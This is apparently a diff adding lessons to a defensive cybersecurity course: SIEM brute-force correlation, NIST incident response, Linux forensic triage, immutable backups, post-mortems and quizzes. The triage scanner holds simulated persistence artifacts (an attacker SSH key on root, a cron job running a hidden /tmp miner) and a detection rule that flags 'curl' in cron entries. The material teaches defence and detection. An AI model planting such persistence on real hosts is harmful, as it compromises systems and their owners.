+                "content": "from collections import defaultdict\n\n# Normalized telemetry stream\nEVENTS = [\n    {\"ts\": 100, \"src_ip\": \"198.51.100.88\", \"user\": \"ops\", \"action\": \"ssh_fail\"},\n    {\"ts\": 104, \"src_ip\": \"198.51.100.88\", \"user\": \"ops\", \"action\": \"ssh_fail\"},\n    {\"ts\": 108, \"src_ip\": \"198.51.100.88\", \"user\": \"ops\", \"action\": \"ssh_fail\"},\n    {\"ts\": 115, \"src_ip\": \"198.51.100.88\", \"user\": \"ops\", \"action\": \"ssh_success\"},\n    {\"ts\": 130, \"src_ip\": \"198.51.100.88\", \"user\": \"ops\", \"action\": \"sudo_root\"},\n    {\"ts\": 200, \"src_ip\": \"10.0.1.5\",      \"user\": \"deploy\", \"action\": \"ssh_success\"},\n]\n\nfail_counts = defaultdict(int)\nrecent_compromise = {}\n\nfor ev in EVENTS:\n    ip, user, act, ts = ev[\"src_ip\"], ev[\"user\"], ev[\"action\"], ev[\"ts\"]\n    if act == \"ssh_fail\":\n        fail_counts[ip] += 1\n    elif act == \"ssh_success\" and fail_counts[ip] >= 3:\n        recent_compromise[user] = (ip, ts)\n        print(f\"[HIGH ALERT] t={ts} Brute-force followed by SSH success: user={user} ip={ip} (prior fails={fail_counts[ip]})\")\n    elif act == \"sudo_root\" and user in recent_compromise:\n        comp_ip, comp_ts = recent_compromise[user]\n        if ts - comp_ts <= 120:\n            print(f\"[CRITICAL]   t={ts} Privilege escalation after suspicious login: user={user} ip={comp_ip}\")"
+              }
+            ],
+            "exercises": [
+              {
+                "type": "exercise",
+                "question": "Why is a correlation rule for *'brute-force failures followed by a successful login'* far more actionable than alerting on every failed SSH attempt?"
+              },
+              {
+                "type": "exercise",
+                "question": "What happens to a SOC team's Mean Time to Detect (MTTD) when noisy, untuned rules generate hundreds of false positives per shift, and how does Detection-as-Code help?"
+              }
+            ]
+          },
+          {
+            "title": "Incident Response Lifecycle & Linux Forensics",
+            "description": "Execute structured incident response following NIST SP 800-61, preserve volatile Linux evidence before rebooting, and hunt for common persistence mechanisms.",
+            "concepts": [
+              "NIST SP 800-61 IR Lifecycle",
+              "Order of Volatility",
+              "Network Containment vs. Evidence Preservation",
+              "Linux Persistence Hunting",
+              "Indicators of Compromise (IOCs)"
+            ],
+            "contentParts": [
+              {
+                "type": "explanation",
+                "header": "The NIST Incident Response Lifecycle",
+                "content": "When a breach is detected, panic causes mistakes — like rebooting a compromised server (which wipes RAM and active network sockets) or deleting malware before capturing its hash. Follow the **NIST SP 800-61** lifecycle:\n\n1. **Preparation**: Backups, hardened baselines, centralized logs, contact trees, and tested runbooks.\n2. **Detection & Analysis**: Confirm scope, timeline, initial entry vector, and affected accounts/hosts.\n3. **Containment**: Stop the bleeding (isolate the host's network security group/VLAN, revoke compromised credentials/tokens) *without* destroying volatile forensic evidence.\n4. **Eradication**: Rebuild compromised hosts from clean, immutable images rather than trying to 'hand-clean' a rooted server, and patch the root vulnerability.\n5. **Recovery**: Restore verified clean data, rotate all secrets, and monitor closely for re-entry.\n6. **Post-Incident Activity**: Blameless post-mortem and control improvements."
+              },
+              {
+                "type": "explanation",
+                "header": "Order of Volatility & Linux Persistence Triage",
+                "content": "During forensic collection, gather evidence from **most volatile to least volatile**: CPU/RAM & active network connections (`ss -anp`), running processes (`ps auxf`, `/proc/<pid>`), open unlinked files (`lsof +L1`), then disk logs and filesystem artifacts — hashing every collected artifact (`sha256sum`) for chain of custody.\n\nWhen hunting for attacker **persistence** on Linux, inspect:\n- Unauthorized keys in `~/.ssh/authorized_keys` and `/root/.ssh/authorized_keys`.\n- Unexpected entries in `/etc/crontab`, `/etc/cron.d/*`, and `systemd` timers/units.\n- New UID 0 users in `/etc/passwd` or unexpected `sudoers` rules.\n- Modified shell startup files (`/etc/profile`, `~/.bashrc`)."
+              },
+              {
+                "type": "diagram",
+                "header": "NIST SP 800-61 Incident Response Lifecycle",
+                "caption": "Incident response is a continuous feedback loop where post-incident lessons strengthen future preparation.",
+                "content": "flowchart LR\n    Prep[\"1. Preparation\"] --> Det[\"2. Detection & Analysis\"]\n    Det --> Cont[\"3. Containment\"]\n    Cont --> Erad[\"4. Eradication\"]\n    Erad --> Rec[\"5. Recovery\"]\n    Rec --> Post[\"6. Post-Incident Lessons\"]\n    Post --> Prep"
+              },
+              {
+                "type": "code",
+                "header": "Linux Persistence & IOC Triage Scanner",
+                "language": "python",
+                "content": "import hashlib\n\n# Known-bad file hashes (threat intel IOCs)\nKNOWN_MALICIOUS_HASHES = {\n    hashlib.sha256(b\"malicious-cryptominer-binary\").hexdigest(): \"Linux.CoinMiner.Sample\",\n}\n\n# Simulated host triage snapshot\nhost_snapshot = {\n    \"files\": {\n        \"/usr/bin/nginx\": b\"legitimate-nginx-binary\",\n        \"/tmp/.systemd-helper\": b\"malicious-cryptominer-binary\",\n    },\n    \"authorized_keys\": {\n        \"ops\": [\"ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAI_APPROVED_OPS ops@corp\"],\n        \"root\": [\"ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAI_UNKNOWN_KEY attacker@bad\"],\n    },\n    \"cron_jobs\": [\n        \"0 3 * * * root /usr/local/bin/db-backup.sh\",\n        \"*/5 * * * * root /tmp/.systemd-helper --quiet\",\n    ],\n}\n\nAPPROVED_KEYS = {\"ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAI_APPROVED_OPS ops@corp\"}\n\nprint(\"=== IOC & Persistence Triage Report ===\")\nfor path, blob in host_snapshot[\"files\"].items():\n    digest = hashlib.sha256(blob).hexdigest()\n    if digest in KNOWN_MALICIOUS_HASHES:\n        print(f\"[IOC MATCH]   {path} matches {KNOWN_MALICIOUS_HASHES[digest]} ({digest[:12]}...)\")\n\nfor user, keys in host_snapshot[\"authorized_keys\"].items():\n    for k in keys:\n        if k not in APPROVED_KEYS:\n            print(f\"[PERSISTENCE] Unauthorized SSH key for user `{user}`: {k[:48]}...\")\n\nfor job in host_snapshot[\"cron_jobs\"]:\n    if \"/tmp/\" in job or \"curl\" in job:\n        print(f\"[SUSPICIOUS]  Cron entry: {job}\")"
+              }
+            ],
+            "exercises": [
+              {
+                "type": "exercise",
+                "question": "Why should an incident responder isolate a compromised Linux VM at the network/firewall layer *before* shutting it down or rebooting it?"
+              },
+              {
+                "type": "exercise",
+                "question": "Why is rebuilding a root-compromised server from a clean golden image (Infrastructure as Code) strongly preferred over manually deleting the malware binary and leaving the server in production?"
+              }
+            ]
+          },
+          {
+            "title": "Post-Mortems, Resilience & Continuous Security",
+            "description": "Turn incidents into lasting engineering resilience through blameless post-mortems, 3-2-1 immutable backups, tabletop drills, and MTTD/MTTR metrics.",
+            "concepts": [
+              "Blameless Post-Mortems",
+              "Root Cause Analysis (5 Whys)",
+              "3-2-1 Immutable Backup Rule",
+              "MTTD & MTTR Metrics",
+              "Tabletop Exercises"
+            ],
+            "contentParts": [
+              {
+                "type": "explanation",
+                "header": "Blameless Post-Mortems and Root Cause Analysis",
+                "content": "When a security incident ends, blaming an individual engineer ('Alice misconfigured the firewall') creates a culture of fear where people hide mistakes instead of reporting them early. **Blameless post-mortems** assume engineers acted with the best information they had and ask *what systemic guardrails failed*:\n- Why was a manual firewall edit possible without peer review or CI validation?\n- Why did no automated drift detector alert within 5 minutes?\n\nEvery post-mortem produces concrete, assigned, time-bound action items that permanently eliminate the failure class."
+              },
+              {
+                "type": "explanation",
+                "header": "Ransomware Resilience: 3-2-1 Immutable Backups & Drills",
+                "content": "Modern ransomware attackers explicitly hunt for and delete online backups before encrypting production disks. True operational resilience requires the **3-2-1-1-0 backup rule**:\n- **3** copies of critical data,\n- on **2** different media types,\n- **1** copy stored off-site,\n- **1** copy **immutable / air-gapped** (WORM object lock where even compromised production admin credentials cannot delete it),\n- **0** errors verified by **regular automated restore drills** (an untested backup is not a backup).\n\nTrack **MTTD (Mean Time to Detect)** and **MTTR (Mean Time to Respond/Recover)** across quarterly **tabletop exercises** so your team practices containment under zero-stress conditions before a real crisis hits."
+              },
+              {
+                "type": "diagram",
+                "header": "3-2-1 Immutable Backup & Recovery Verification",
+                "caption": "Separating backup credentials and enforcing WORM immutability ensures clean recovery even after full production compromise.",
+                "content": "flowchart LR\n    Prod[\"Production DB\"] --> Local[\"Local Snapshot (Fast Rollback)\"]\n    Prod -->|\"Encrypted Push\"| Offsite[\"Off-Site Object Storage<br/>(Immutable WORM Lock)\"]\n    Offsite -->|\"Automated Weekly Drill\"| Staging[\"Isolated Restore Test VM\"]\n    Staging --> Verify{\"Integrity & App<br/>Checks Pass?\"}\n    Verify -->|Yes| Ready[\"Verified Recovery Posture\"]\n    Verify -->|No| Alert[\"Page SRE / Security Team\"]"
+              },
+              {
+                "type": "code",
+                "header": "Incident Timeline & MTTD/MTTR Metrics Calculator",
+                "language": "python",
+                "content": "from datetime import datetime\n\n# Sample historical incidents (UTC ISO timestamps)\nINCIDENTS = [\n    {\n        \"id\": \"INC-2026-01\",\n        \"occurred\": \"2026-10-02T02:00:00Z\",\n        \"detected\": \"2026-10-02T02:25:00Z\",\n        \"contained\": \"2026-10-02T02:55:00Z\",\n        \"recovered\": \"2026-10-02T04:10:00Z\",\n    },\n    {\n        \"id\": \"INC-2026-02\",\n        \"occurred\": \"2026-11-15T14:10:00Z\",\n        \"detected\": \"2026-11-15T14:18:00Z\",\n        \"contained\": \"2026-11-15T14:33:00Z\",\n        \"recovered\": \"2026-11-15T15:00:00Z\",\n    },\n]\n\ndef parse_ts(s: str) -> datetime:\n    return datetime.fromisoformat(s.replace(\"Z\", \"+00:00\"))\n\nmttd_mins, mttc_mins, mttr_mins = [], [], []\nfor inc in INCIDENTS:\n    t0, t1, t2, t3 = (parse_ts(inc[k]) for k in (\"occurred\", \"detected\", \"contained\", \"recovered\"))\n    d = (t1 - t0).total_seconds() / 60\n    c = (t2 - t1).total_seconds() / 60\n    r = (t3 - t1).total_seconds() / 60\n    mttd_mins.append(d); mttc_mins.append(c); mttr_mins.append(r)\n    print(f\"{inc['id']}: Detect={d:.0f}m | Contain={c:.0f}m | Recover={r:.0f}m\")\n\nprint(f\"\\nAverages -> MTTD: {sum(mttd_mins)/len(mttd_mins):.1f}m | MTTC: {sum(mttc_mins)/len(mttc_mins):.1f}m | MTTR: {sum(mttr_mins)/len(mttr_mins):.1f}m\")"
+              }
+            ],
+            "exercises": [
+              {
+                "type": "exercise",
+                "question": "Why does an off-site cloud backup bucket still fail against a determined ransomware attacker if the production server's IAM role has `s3:DeleteObject` permission on that bucket?"
+              },
+              {
+                "type": "exercise",
+                "question": "Draft three blameless post-mortem action items for an incident where a staging database backup was accidentally exposed on a public port for 4 hours."
+              }
+            ]
+          }
+        ],
+        "quiz": [
+          {
+            "question": "In the STRIDE threat modeling framework, which category describes an attacker modifying data in transit or altering a database record without authorization?",
+            "options": [
+              "Spoofing",
+              "Tampering",
+              "Repudiation",
+              "Denial of Service"
+            ],
+            "correctOptionIndex": 1,
+            "explanation": "Tampering covers unauthorized modification of data at rest or in transit, mitigated by integrity controls like TLS, HMAC, and FIM."
+          },
+          {
+            "question": "Why should a SIEM detection rule correlate multiple signals (e.g., brute-force failures followed by login success and sudo) instead of alerting on every single failed SSH login?",
+            "options": [
+              "SIEMs cannot read single lines of text",
+              "Correlated behavioral rules maximize signal-to-noise ratio and prevent analyst alert fatigue",
+              "Failed SSH logins are never logged on Linux",
+              "Correlation eliminates the need for SSH keys"
+            ],
+            "correctOptionIndex": 1,
+            "explanation": "Single failed logins are constant internet background noise; correlating failure bursts with subsequent success and escalation produces high-fidelity alerts."
+          },
+          {
+            "question": "Following the forensic Order of Volatility during a Linux incident, which evidence should be collected FIRST?",
+            "options": [
+              "Archived backups from last month",
+              "Active memory, running processes, and live network connections before shutting down or rebooting",
+              "Disk partition tables after a reboot",
+              "Printed hardware invoices"
+            ],
+            "correctOptionIndex": 1,
+            "explanation": "RAM, active sockets, and running process state vanish immediately upon power-off or reboot, so they must be preserved before disk artifacts."
+          },
+          {
+            "question": "What makes an immutable (WORM) off-site backup essential for ransomware resilience?",
+            "options": [
+              "It compresses files 10x smaller than gzip",
+              "Even if attackers compromise production admin credentials, they cannot encrypt or delete locked backup snapshots during the retention window",
+              "It automatically patches Linux kernels",
+              "It eliminates the need to test restores"
+            ],
+            "correctOptionIndex": 1,
+            "explanation": "Write-Once-Read-Many (WORM) object locks prevent deletion or overwriting even by compromised administrative accounts."
+          },
+          {
+            "question": "What is the primary goal of a blameless post-mortem after a security incident?",
+            "options": [
+              "To identify which engineer should be reprimanded",
+              "To uncover systemic gaps in tooling, automation, and guardrails and implement durable fixes so the failure class cannot recur",
+              "To avoid writing any documentation about the incident",
+              "To disable alerting so fewer incidents are reported"
+            ],
+            "correctOptionIndex": 1,
+            "explanation": "Blameless post-mortems foster psychological safety and focus engineering effort on systemic defenses rather than human punishment."
+          }
+        ],
+        "project": {
+          "title": "End-to-End Incident Response Playbook & SIEM Triage Simulator",
+          "brief": "Combine threat modeling, SIEM detection engineering, and Linux forensic triage into a capstone defensive toolkit for a production Linux web application.",
+          "steps": [
+            "Draw a Mermaid Data-Flow Diagram for a 3-tier Linux web app and complete a 6-row STRIDE threat register mapping one threat and mitigation per STRIDE letter.",
+            "Write a Python SIEM correlation engine that ingests normalized auth, sudo, and firewall logs and detects at least two multi-stage attack patterns without false positives on benign traffic.",
+            "Extend the script with a forensic triage module that checks file SHA-256 hashes against an IOC list and audits SSH `authorized_keys` and cron jobs for unauthorized persistence.",
+            "Draft a concise NIST SP 800-61 containment and eradication runbook specifying exact steps for network isolation, evidence preservation, secret rotation, and clean rebuild.",
+            "Run a simulated incident scenario through your toolkit and compute the resulting MTTD and MTTR metrics in a blameless post-mortem summary."
+          ],
+          "deliverable": "A Python SIEM & triage toolkit (`ir_triage_kit.py`), a Mermaid DFD + STRIDE register, a NIST IR runbook, and a sample post-mortem report.",
+          "criteria": [
+            "STRIDE register covers all 6 categories with concrete, technically sound mitigations.",
+            "SIEM correlator triggers accurate alerts on multi-stage attack fixtures and zero alerts on benign fixtures.",
+            "Forensic triage accurately detects tampered hashes, unauthorized SSH keys, and suspicious cron entries.",
+            "IR runbook follows NIST phases, respects order of volatility, and concludes with systemic post-mortem improvements."
+          ]
+        }
+      }
+    ]
+  }
+}
